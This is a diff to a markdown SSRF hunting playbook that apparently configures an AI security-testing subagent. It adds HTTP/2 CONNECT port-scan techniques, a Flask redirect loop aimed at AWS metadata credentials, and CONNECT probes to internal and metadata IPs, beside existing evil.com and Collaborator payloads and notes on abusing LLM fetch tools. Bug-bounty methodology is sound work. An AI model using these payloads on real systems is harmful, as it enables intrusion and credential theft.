@@ -1,5 +1,5 @@
 ---
-description: "Hunting skill for ssrf vulnerabilities. Built from 153 publicly-disclosed HackerOne SSRF reports (H1 #ID-only citations) spanning cloud-metadata SSRF (AWS IMDSv1, GCP v1/v1beta1, Azure IMDS, DO, Oracle, OpenStack), DNS rebinding (TOCTOU, CNAME-chain, resolution-failure disable), gopher/git:///ipfs:// protocol smuggling to Redis/SMTP/RCE, headless-browser PDF/screenshot chains, SVG/xlink-href and ffmpeg m3u8/concat payloads, webhook/oEmbed/Web-Push endpoint-registration sinks, and error-string/status-code/fault-code/cURL-code port-scan oracles. Use when hunting SSRF on any target — OOB Collaborator confirmation mandatory for blind cases."
+description: "Hunting skill for ssrf vulnerabilities. Built from 153 publicly-disclosed HackerOne SSRF reports (H1 #ID-only citations) spanning cloud-metadata SSRF (AWS IMDSv1, GCP v1/v1beta1, Azure IMDS, DO, Oracle, OpenStack), DNS rebinding (TOCTOU, CNAME-chain, resolution-failure disable), gopher/git:///ipfs:// protocol smuggling to Redis/SMTP/RCE, headless-browser PDF/screenshot chains, SVG/xlink-href and ffmpeg m3u8/concat payloads, webhook/oEmbed/Web-Push endpoint-registration sinks, and error-string/status-code/fault-code/cURL-code port-scan oracles, HTTP/2 CONNECT multiplexed forward-proxy tunnel port-scan (fl0mb). Use when hunting SSRF on any target — OOB Collaborator confirmation mandatory for blind cases."
 mode: subagent
 permission:
   read: allow
@@ -149,6 +149,7 @@ SSRF is highest-value when the target runs on cloud infrastructure (AWS, GCP, Az
 - **Diagram / media / document renderers** — PlantUML `!include`, mermaid links, video-to-GIF converters (imgur `/vidgif`), PDF/template renderers, image-classification ML endpoints: they fetch URLs server-side as a side effect of "processing" (#689245, #247680, #265050, #409701, #206894)
 - **Local developer tooling bound to localhost** — MCP/dev servers, headless-Chrome remote-debugging ports (9222), SQLite-engine agents: DNS-rebindable, no Origin check; turn a browsing victim into an SSRF proxy into their LAN + steal request history (#3176157, #781295)
 - **Web Push / notification endpoint registration** — subscribe an arbitrary `endpoint` URL, the server POSTs to it blindly (#3608558, #411865)
+- **Forward proxies with CONNECT enabled** — classic HTTP/1 CONNECT tunnels the whole TCP connection; HTTP/2 CONNECT (RFC 9113) tunnels **per-stream**, so a single HTTP/2 connection multiplexes dozens of independent tunnels — HEADERS-only per `ip:port` (no DATA needed) = efficient internal port scan past monitors that only inspect HTTP/1 CONNECT (Envoy `allow_connect`, Apache `AllowCONNECT`/`ProxyRequests`, Squid; fl0mb 2025). Extended CONNECT: WebSockets RFC 8441, UDP MASQUE RFC 9298, raw IP RFC 9484.
 
 Payouts are highest when SSRF reaches: cloud credentials → account takeover, internal admin APIs → data exfil, or chains to RCE.
 
@@ -312,11 +313,13 @@ X-Cache headers revealing internal hostnames
 - **GCP** — any service fetching URLs that runs on Compute Engine/GKE; check `computeMetadata/v1beta1/` (no `Metadata-Flavor` header needed)
 - **Node.js/Python** with URL-fetching libraries (`requests`, `node-fetch`, `axios`, `undici`) — test for parser-divergence and redirect-following bugs (#1663788, #2429894)
 - **libcurl/curl backends** — test codepage Best-Fit conversion, IPv6 zone stripping, zero-padded IPv4-mapped IPv6 (#2552179, #2814750, #2493548); enumerate enabled protocol wrappers first (`file:// dict:// gopher:// ftp:// sftp:// scp:// tftp:// pop3:// imap:// smtp://`)
+- **C++/libcurl binaries behind JSON-parsing wrappers** (enterprise software) — 200 responses swallowed by the parser, `500` (or >5-redirect) error states echoed raw: run the redirect-loop status-code sweep to dump the full response (Searchlight/Assetnote)
 - **Headless browsers** (PDF/screenshots) — extremely high value
 - **XML/SVG/DSPL/CSV parsers** — XXE-style and `xlink:href`/`fill=url()` SSRF vector (#409701, #265050, #742808)
 - **OAuth/webhook/Web-Push registration** endpoints
 - **ffmpeg/Lavf image-video processors** — m3u8 HLS + `concat:`/`subfile:` protocols (#115857, #115978)
 - **Sentry / crash-report ingestion** — fetches stackframe `filename` server-side (#374737)
+- **Forward proxies / service meshes** — Envoy (`upgrade_type: CONNECT` + `connect_config`, `http2_protocol_options.allow_connect: true`, dynamic_forward_proxy), Apache httpd (`ProxyRequests on`, `Protocols h2c`, `AllowCONNECT`), Squid, HAProxy — each is an internal-port-scan / tunnel SSRF surface even when no app-level URL param exists (#310036 family)
 
 ### Non-URL-Parameter SSRF Surfaces (hunt these, not just `?url=`)
 SSRF doesn't always arrive through a URL param. The corpus proves these surface classes fetch attacker-supplied destinations:
@@ -330,6 +333,7 @@ SSRF doesn't always arrive through a URL param. The corpus proves these surface 
 - **Redirect service chaining** — the fetch function isn't a param; the *redirect target* is (Discourse image → 302 → gopher/ftp, tinyurl → internal). See Redirect-Based SSRF.
 - **Request headers that select destination** — a proxy/analytics layer may use a header to pick the backend. Beyond `Referer`, test `X-BEResource`, `X-AnonResource-Backend` (Exchange CVE-2021-26855 #1119224), `X-ProxyUser-Auth-Token`, and arbitrary `x-*` headers that the server trusts for backend routing.
 - **Host-header manipulation** — if the server builds an outbound URL or backend route from the incoming `Host` header, forging `Host` makes it connect anywhere (#398799).
+- **Email `List-Unsubscribe` one-click fetch (RFC 2369 / RFC 8058)** — webmail that server-side fetches the header's `http(s)` URI when the user clicks unsubscribe (RFC 8058 adds `List-Unsubscribe-Post: List-Unsubscribe=One-Click`) is an SSRF sink driven by a crafted *email*, not a URL param. Nextcloud Mail: internal-destination SSRF gated on `'allow_local_remote_servers' => true` or supporting factors (H1 #2902856 triage); HTTPS unsubscribe requires a valid DKIM signature — sign the test email with your selector/domain/private key. Delivery: SMTP-send with an OOB URI in `List-Unsubscribe`, open the message in the victim mailbox, click unsubscribe.
 
 ---
 
@@ -374,6 +378,7 @@ SSRF doesn't always arrive through a URL param. The corpus proves these surface 
    - Redirect can **carry userinfo** that becomes an internal `Authorization: Basic` header (#187520, #204513).
    - Some filters block 301/302 but follow **303 See Other** — test all three (#508459).
    - The validator may check only the **initial host**, never the redirect destination or the post-DNS IP.
+   - **Redirect-loop status-code sweep** — if only `500` responses come back verbatim, serve a 3xx loop with incrementing codes (`301+n`): crossing the app's >5-redirect error state dumps the whole chain **plus the final 200 body**, converting a blind fetcher into full-read (Searchlight/Assetnote).
 
 9. **Test JavaScript-execution contexts** (headless browsers, PDF renderers):
    - Inject `<script>` tags that make `XMLHttpRequest` or `fetch()` calls to internal services, or `<iframe src=...>` — if the iframe is filtered, wrap it: `<svg><style><h1/><iframe src="...">` (#1115139).
@@ -390,6 +395,7 @@ SSRF doesn't always arrive through a URL param. The corpus proves these surface 
     - cURL error-code differential: open non-HTTP `CURLE_RECV_ERROR`(56), refused `CURLE_COULDNT_CONNECT`(7), filtered/timeout `CURLE_OPERATION_TIMEDOUT`(28) (#50537)
     - XML-RPC/oEmbed fault codes (e.g. `faultCode 17` reachable vs `16` unreachable) (#406387)
     - Port-scan targets that echo banners in "wrong status line" errors (#158016)
+    - HTTP/2 CONNECT: HEADERS-only `:status 200` = open; `:status 503` + RST_STREAM (`CONNECT_ERROR` Envoy / `NO_ERROR` Apache) = closed — all multiplexed on one connection (fl0mb)
 
 11. **Trigger the operation twice / re-run the job** — one-time-per-invocation SSRF defenses often don't apply on the second run (#369451), or the first fetch only happens past a one-time guard.
 
@@ -559,6 +565,27 @@ Redirect dialect tips (corpus-proven):
 - **IPv4-mapped-IPv6 redirect target** — `Location: http://[::ffff:a9fe:a9fe]/` is the compressed form of 169.254.169.254, missed by naive IPv4 filters (#2301565).
 - **Trailing `?` / `#`** on the redirect target so the backend's appended path (`/statements`, `/volumes`) lands harmlessly and the metadata root answers (#1628102, #776017).
 
+### HTTP Redirect Loop -> Force Error State that Dumps the Full Response (Searchlight/Assetnote)
+
+When the app **follows redirects but never returns the 200 body** (success responses hit a JSON/parse error path and are swallowed), a redirect loop that increments the status code on each hop can push the HTTP client into an **application-level error state** that dumps the entire redirect chain **plus the final 200 OK body** — the technique that turned blind SSRF into full-read and stole AWS metadata credentials.
+
+Testing flow (interrogate before you exploit):
+1. **Status-code handling first** — few redirects -> `Exception: Invalid JSON`; >30 redirects -> `NetworkException` (libcurl MAX_REDIRECTS). Test `401`/`500` individually: a plain `500` from your server already returns the **full HTTP response** to the attacker.
+2. **Metadata targets always answer 200** — you cannot make IMDS return 500, so induce the error state client-side: loop 3xx with `code = 301 + count` (305 USE PROXY, 306, 307, 308, 309, 310 UNKNOWN...).
+3. **More than five redirects** triggers the app's own error handler (not libcurl) which serializes the whole chain — the leaked dump starts at `HTTP/1.1 305 USE PROXY` and includes the final `HTTP/1.1 200 OK` + body (AWS keys).
+4. After N hops (paper: 10), `redirect()` to the real target: `http://169.254.169.254/latest/meta-data/iam/security-credentials/role-name`.
+
+```python
+@app.route('/redir', methods=['GET', 'POST'])
+def redir():
+    n = int(request.args.get('count', 0)) + 1
+    if n >= 10:  # after 10 redirects, go to the final SSRF location
+        return redirect("http://169.254.169.254/latest/meta-data/iam/security-credentials/", code=302)
+    return redirect(f"/redir?count={n}", code=301 + n)  # status increments each hop
+```
+
+Preconditions: app follows redirects; backend is C++/libcurl under a JSON-parsing wrapper; success responses are parsed-and-suppressed while error states surface raw. Root cause is application-level (>5-redirect error state), so it survives libcurl upgrades and works wherever "500 echoes the body but 200 does not."
+
 ### JavaScript-Based SSRF (headless browser contexts)
 ```javascript
 // Exfil via fetch
@@ -594,6 +621,7 @@ Where an endpoint hides the response, use the *variation* it leaks per target to
 - **Banner-in-error** — `wrong status line: "SSH-2.0-OpenSSH_6.6.1p1"` reflects the remote service banner, turning SSRF into a banner scanner (#158016).
 - **First-byte response leak** — only the first character of an internal response appears in the app's error log (#809248); klog verbosity=10 dumps the full body into `kube-apiserver.INFO` (#941178).
 - **Response-body option output** — a fetch-into-file + downloadable feature turns blind SSRF into full read-back (#1364797, #1595006).
+- **HTTP/2 CONNECT stream oracle** — `:status 200` = open; `:status 503` + DATA error body + `RST_STREAM` (`CONNECT_ERROR` Envoy / `NO_ERROR` Apache) = closed/refused; correlation by stream ID on a single multiplexed connection (fl0mb).
 
 These gather where timing flutters; pick whichever the target leaks and standardize on it.
 
@@ -628,6 +656,38 @@ GET / HTTP/1.1
 Host: www.target.com:80@COLLABORATOR.burpcollaborator.net
 ```
 Leaks internal IP, Auth, cookies, and `X-BlueCoat-Via` trace headers to the attacker host.
+
+### HTTP/2 CONNECT — multiplexed forward-proxy tunnel / internal port scan (fl0mb)
+
+HTTP/2 CONNECT (RFC 9113) does **not** hijack the TCP connection (HTTP/1 behavior); each tunnel is a single stream. Multiple independent CONNECT tunnels share one HTTP/2 connection — HEADERS with `:method: CONNECT` + `:authority: host:port`, then DATA frames on that stream ID. For **port scanning** you only need the response HEADERS; no DATA frames:
+
+```
+# Open port   -> HEADERS frame, :status 200
+# Closed port -> HEADERS :status 503 + DATA error + RST_STREAM
+#               Envoy: RST_STREAM error CONNECT_ERROR; Apache httpd: RST_STREAM NO_ERROR
+```
+
+Detection (probe whether the edge speaks HTTP/2 CONNECT at all):
+```bash
+# h2c prior-knowledge (no TLS): nghttp/Go http2.Framer after ClientPreface
+# TLS: ALPN NextProtos=["h2"]
+# Send SETTINGS, await peer SETTINGS+ACK, then HEADERS:
+#   :method = CONNECT
+#   :authority = 127.0.0.1:6443   # try RFC1918 / localhost / metadata IPs
+# Odd stream IDs only (client-initiated); EndStream=false
+```
+
+Scanner shape (one TCP connection, N streams):
+1. Dial TLS/`h2` (or plaintext h2c) to the proxy; write `PRI * HTTP/2.0\r\n\r\nSM\r\n\r\n` + SETTINGS.
+2. For each `ip:port`: new odd stream ID, HPACK `:method=CONNECT` + `:authority=ip:port`, HEADERS(EndHeaders=true, EndStream=false).
+3. Correlate MetaHeadersFrame/RST_STREAM per stream → open/closed map. Reference implementation: `github.com/fl0mb/HTTP2-CONNECT-Tunnel` (Go, `net.Conn` wrapper over the stream allows TLS+HTTP/1 inside the tunnel for read-back).
+
+Why it matters for SSRF:
+- **Efficiency:** hundreds of internal ports scanned over a single connection (no new TCP per probe).
+- **Monitoring gap:** IDS/WAF rules written for HTTP/1 `CONNECT host:port` lines often do not reassemble multiplexed HTTP/2 HEADERS — the scan may be invisible to them.
+- **Tunnel ≠ scan:** once `:status 200`, wrap the stream as `net.Conn`, layer TLS, and speak any protocol to the internal host (full read SSRF, not just open/closed).
+
+Known implementations that honor it: **Envoy** (`connect_matcher` + `upgrade_configs: CONNECT` + `http2_protocol_options.allow_connect: true`, often with `dynamic_forward_proxy` — test if destination is restricted to external or also internal), **Apache httpd** (`mod_proxy_connect`, `AllowCONNECT 443 80 ...`, `Protocols h2c`). Also plan for **extended CONNECT**: RFC 8441 WebSocket (`:protocol: websocket`), RFC 9298 UDP datagrams (MASQUE), RFC 9484 raw IP proxying.
 
 ### Grep Patterns for Source Code Review
 ```bash
@@ -685,6 +745,10 @@ ffuf -w $HOME/openswarm/wordlists/dirbrute/params.txt \
 16. **SSRF via config/flag injection** — a URL-derived string is spliced into a config or CLI flag: git `-c http.<url>.proxy` from `import_url` (#855276), Solr `masterUrl` replication (#1183472), `ShopifyAPI port: @host` re-parse (#423437).
 
 17. **Windows UNC path resolution** — Apache on Windows resolves `\\host\share` request paths, connecting to attacker hosts and leaking NTLM hashes (#2585385, #2612028).
+
+18. **Forward proxy CONNECT without destination restriction** — a misconfigured forward proxy (Envoy `allow_connect` + dynamic_forward_proxy, Apache `ProxyRequests`/`AllowCONNECT`, Squid) accepts CONNECT to RFC1918/localhost/metadata IPs. HTTP/2 multiplexing turns one connection into a high-speed internal port scanner; extended CONNECT (RFC 8441/9298/9484) widens to WebSocket/UDP/IP tunnels. Restrict CONNECT destinations; disable CONNECT on untrusted listeners; inspect h2 HEADERS, not just the HTTP/1 request line.
+
+19. **Success-path suppression with error-path reflection** — the fetcher parses "successful" (200) responses and drops them when parsing fails, but reflects raw responses on 500/exception states. A redirect loop with incrementing status codes forces the application-level error state (>5 redirects) and dumps the whole chain including the final 200 body — turning a blind fetcher into a full-read oracle (Searchlight/Assetnote).
 
 ---
 
@@ -789,11 +853,30 @@ http://169.254.169.254:80@evil.com/
 //169.254.169.254/
 ```
 
+### Proxy-CONNECT bypasses (no app URL param needed)
+```
+# HTTP/1 classic: ask the edge proxy to open the tunnel
+CONNECT 127.0.0.1:6443 HTTP/1.1
+Host: 127.0.0.1:6443
+
+# HTTP/2 (TLS ALPN h2 or h2c prior-knowledge): HEADERS-only scan, one connection
+#   :method: CONNECT
+#   :authority: 169.254.169.254:80
+# Multiplex many odd stream IDs; correlate :status 200 vs 503+RST_STREAM (fl0mb)
+```
+May evade monitors that only parse HTTP/1 CONNECT; try both HTTP/1 and HTTP/2 against the same proxy:443/8080.
+
 ### TOCTOU (Time-of-Check vs Time-of-Use)
 - Validate URL → sleep → redirect to internal (race condition with DNS rebinding)
 - Register a domain with 0-TTL, rotate DNS between validation and fetch calls
 - DNS-resolution failure on the *first* lookup can skip the rebinding defense entirely (#632101)
 - Re-running the job/operation the 2nd time may skip one-time guards (#369451)
+
+### Test-only validation / save-doesn't-validate (frontend-trust) — PostHog (ZDI-25-097 / ZDI-25-096)
+
+Validation wired into the **"test connection" endpoint only** is a lie: the persist/save path and the async worker that *actually performs the fetch* never re-validate. PostHog shape: the webhook *test* endpoint runs `raise_if_user_provided_url_unsafe` + `PublicIPOnlyHttpAdapter` (fix lineage CVE-2023-46746, GHSL-2023-185 / GHSA-wqqw-r8c5-j67c), but `PATCH` project save stores the raw URL with zero checks; the Rust hook-worker (`hook-worker/src/worker.rs` `send_webhook`) fetches it with no filter **and follows redirects**. The validator itself also had a check-order TOCTOU bypass — race/re-check the *saved* object, never trust the test response.
+
+Redirect pivot: a public 302 converts an attacker-POST into a GET against an internal HTTP API (ClickHouse 8123 answers GET with query results → cross-engine SQLi, `hunt-sqli` ClickHouse section). Generic lesson: when a product has both a "test URL" and a "save URL" surface, attack the **save** path with the internal target directly — a clean 4xx from the test endpoint proves nothing about persistence.
 
 ### Two-stage (discovery) SSRF — oEmbed/second fetch (#793704)
 Some endpoints fetch your URL, then parse its response for a **second** URL to re-fetch with no validation. If the app looks for `<link rel="alternate" type="application/json+oembed" href="...">`, point it at a page you control that returns a metadata/internal href:
@@ -812,6 +895,7 @@ Then call the oEmbed endpoint with your page as `url`. The app fetches hop 2 ser
 - If the app emails/webhooks you on fetch *failure*, the **absence** of the failure notice is an open-port oracle (#243277)
 - Fetch-into-file + downloadable output turns blind SSRF into full read-back (#1364797, #1595006)
 - Headless-context: query the Chrome DevTools remote-debugging port (`localhost:9222/json`) to dump every open tab (#781295); use iframe `onload` + `a.click()` reload count as an open/closed port signal (#783392)
+- **Redirect-loop status-code sweep** — if 500s echo the full response but 200s never do, serve incrementing 3xx (`301+n`, 305..310) then hop to the target: the app's >5-redirect error state dumps the whole chain incl. the final 200 body (Searchlight/Assetnote)
 
 ---
 
@@ -997,7 +1081,12 @@ Distilled from 153 publicly-disclosed H1 SSRF reports. Citations are `H1 #ID` + 
 - **#1300585** — Elastic fleet-status synthetic monitor `?url=` structured open/closed oracle (WARNING vs FAILURE).
 - **#358119** — DuckDuckGo `?image_host=` image-proxy SSRF (only scheme whitelisted); view-source for rendered internal UIs.
 - **#508459** — Omise webhook 303 See Other bypass (policy blocks 301/302, follows 303 → AWS metadata).
+- **Searchlight/Assetnote (Shubham Shah)** — HTTP redirect loop: 3xx with incrementing `301+count` (305 USE PROXY → 310 UNKNOWN) crossing the app's >5-redirect error state dumps the entire redirect chain + final 200 OK body; used to steal AWS metadata credentials through a C++/libcurl JSON-wrapped fetcher that otherwise only echoed bodies on 500.
 - **#382048** — SSRF triggered by URL in the `#` fragment of a help/manual page.
+- **Playing with HTTP/2 CONNECT** — fl0mb, blog.flomb.net — HTTP/2 CONNECT (RFC 9113) per-stream tunnels: HEADERS-only internal port scan multiplexed on one connection; `:status 200` vs `503`+`RST_STREAM CONNECT_ERROR/NO_ERROR`; Go scanner `github.com/fl0mb/HTTP2-CONNECT-Tunnel`; Envoy `allow_connect` + Apache `AllowCONNECT` test envs; may bypass HTTP/1-only network inspection; extended CONNECT RFC 8441/9298/9484.
+
+- **Inside PostHog: How SSRF, a ClickHouse SQL Escaping 0day, and Default PostgreSQL Credentials Formed an RCE Chain** — Mehmet Ince (@mdisec), mehmetince.net (mehmetince.net/inside-posthog-how-ssrf-a-clickhouse-sql-escaping-0day-and-default-postgresql-credentials-formed-an-rce-chain-zdi-25-099-zdi-25-097-zdi-25-096). Validation on the webhook *test* endpoint only (`raise_if_user_provided_url_unsafe` + `PublicIPOnlyHttpAdapter`); PATCH save stores unchecked; Rust hook-worker never re-validates and follows redirects → POST→GET onto internal ClickHouse 8123. Vendor fixes ZDI-25-097/ZDI-25-096; related CVE-2024-9710, CVE-2025-1522, CVE-2025-1521; fix lineage CVE-2023-46746 (GHSL-2023-185 / GHSA-wqqw-r8c5-j67c). See Test-only-validation subsection under Bypass Techniques.
+- **Turning List-Unsubscribe into an SSRF/XSS Gadget** — Lauritz Holtmann, (Web-)Insecurity Blog (security.lauritz-holtmann.de/post/xss-ssrf-list-unsubscribe). RFC 2369 `List-Unsubscribe` header abused as an SSRF sink: Nextcloud Mail server-side fetches the header's `http(s)` URI on the user's unsubscribe click (RFC 8058 one-click POST); internal-destination SSRF only with `'allow_local_remote_servers' => true` or supporting factors (H1 #2902856 triage); HTTPS unsubscribe requires a valid DKIM signature — sign the test email. Companion XSS half (Horde CVE-2025-68673 `javascript:` URI) lives in `hunt-xss` stored-render/delivery nuances. Lesson: email-header URI sinks (List-Unsubscribe / List-Help / List-Subscribe) are attacker-controlled fetch targets in any webmail — send via SMTP, never via app URL params.
 
 ---
 
@@ -1021,7 +1110,7 @@ This gate prevents false positives, hallucinated impact, and non-reproducible fi
 - **`hunt-xss`** — Headless/PDF sinks that execute attacker JS make XSS ≈ SSRF: `<iframe>`, `fetch`, `window.location` reach internal+metadata (#341876, #1115139). Chain primitive: stored XSS in a render-on-server feature → full-read SSRF.
 - **`hunt-llm-ai`** — LLMs with fetch_url tools become SSRF proxies bypassing network egress controls. Chain primitive: LLM tool-use (fetch_url) + SSRF → attacker URL exfils chat history and IMDS token from the LLM container.
 - **`hunt-cloud-misconfig`** — Internal-only buckets/APIs become reachable through SSRF egress. Chain primitive: SSRF + DNS rebinding → SSRF-protected-endpoint bypass → internal /admin or private S3 bucket read.
-- **`hunt-host-header` / `hunt-http-smuggling`** — Host-header-driven outbound URLs (#398799, #310036) and CRLF header injection in HTTP clients (#3484431) overlap with header-injection and smuggling hunting.
+- **`hunt-host-header` / `hunt-http-smuggling`** — Host-header-driven outbound URLs (#398799, #310036) and CRLF header injection in HTTP clients (#3484431) overlap with header-injection and smuggling hunting. HTTP/2 CONNECT tunnel/scan (fl0mb) additionally overlaps HTTP/2 frame-level parsing — pair with `burp_send_http2_request`/`burp_create_repeater_tab_http2` for the HEADERS-only probe.
 - **`security-arsenal`** — Load the SSRF IP Bypass Table (11 techniques: decimal IP, IPv6 mapped, octal, suffix dot, NAT64 prefixes, DNS rebinding, redirect chain, etc.) before testing filters.
 - **`triage-validation`** — Apply the OOB-Or-It-Didn't-Happen gate: every blind SSRF claim requires a Burp Collaborator hit with a unique marker before report submission.
 
